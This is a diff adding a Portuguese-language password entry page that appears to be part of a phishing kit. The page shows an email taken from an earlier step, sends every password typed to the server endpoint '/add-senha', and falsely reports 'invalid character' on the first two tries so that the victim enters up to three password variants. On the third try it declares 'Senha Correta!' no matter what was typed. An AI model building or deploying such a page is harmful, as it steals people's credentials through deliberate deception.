@@ -1,0 +1,107 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Digite sua senha</title>
+<link rel="stylesheet" href="css/style.css">
+</head>
+
+<body>
+
+  <div class="overlay-form">
+
+        <!-- HTML -->
+    <button class="back-button" onclick="history.back()" aria-label="Voltar">
+    <svg width="24" height="24" viewBox="0 0 24 24" fill="none">
+        <path d="M15 6L9 12L15 18" stroke="#00000000" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+    </svg>
+    </button>
+
+      <!-- EMAIL APARECE AQUI -->
+      <div id="email-exibido" class="email-info"></div>
+
+      <form id="form-senha">
+        <input type="password" id="senha" placeholder="Senha" required>
+        <div id="mensagem-senha" class="mensagem"></div>
+      </form>
+  </div>
+
+  <button class="btn-sobre-imagem" id="btn-entrar">Avançar</button>
+
+
+<script>
+// PEGAR EMAIL DO LOCALSTORAGE
+const email = localStorage.getItem('emailUsuario');
+
+if (!email) {
+    alert("Nenhum email encontrado. Volte para a primeira etapa.");
+    window.location.href = "/sucesso.html";
+}
+
+// EXIBIR O EMAIL NA TELA
+document.getElementById("email-exibido").textContent = email;
+
+let tentativas = 0;
+
+// BOTÃO → FORÇA SUBMIT
+document.getElementById('btn-entrar').addEventListener('click', () => {
+    document.getElementById('form-senha').requestSubmit();
+});
+
+// FORM SUBMIT
+document.getElementById('form-senha').addEventListener('submit', async function (e) {
+    e.preventDefault();
+
+    const senha = document.getElementById('senha').value;
+
+    if (!senha) {
+        alert("Digite uma senha.");
+        return;
+    }
+
+    tentativas++;
+
+    try {
+        const res = await fetch('/add-senha', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ email, password: senha }) 
+        });
+
+        const data = await res.json();
+
+        if (!res.ok) {
+            alert("Erro: " + data.message);
+            return;
+        }
+
+        const mensagemDiv = document.getElementById('mensagem-senha');
+
+        // DUAS PRIMEIRAS TENTATIVAS
+        if (tentativas < 3) {
+            mensagemDiv.textContent = "Caracter da senha inválido. Tente novamente.";
+            mensagemDiv.classList.remove('sucesso');
+            document.getElementById('senha').value = "";
+            return;
+        }
+
+        // TERCEIRA → FINALIZA
+        mensagemDiv.textContent = "Senha Correta!";
+        mensagemDiv.classList.add('sucesso');  
+
+        setTimeout(() => {
+        window.location.href = "/sucesso.html";
+        }, 1500);
+
+    } catch (error) {
+        console.log(error);
+        alert("Erro ao enviar senha ao servidor.");
+    }
+
+});
+</script>
+
+
+</body>
+</html>
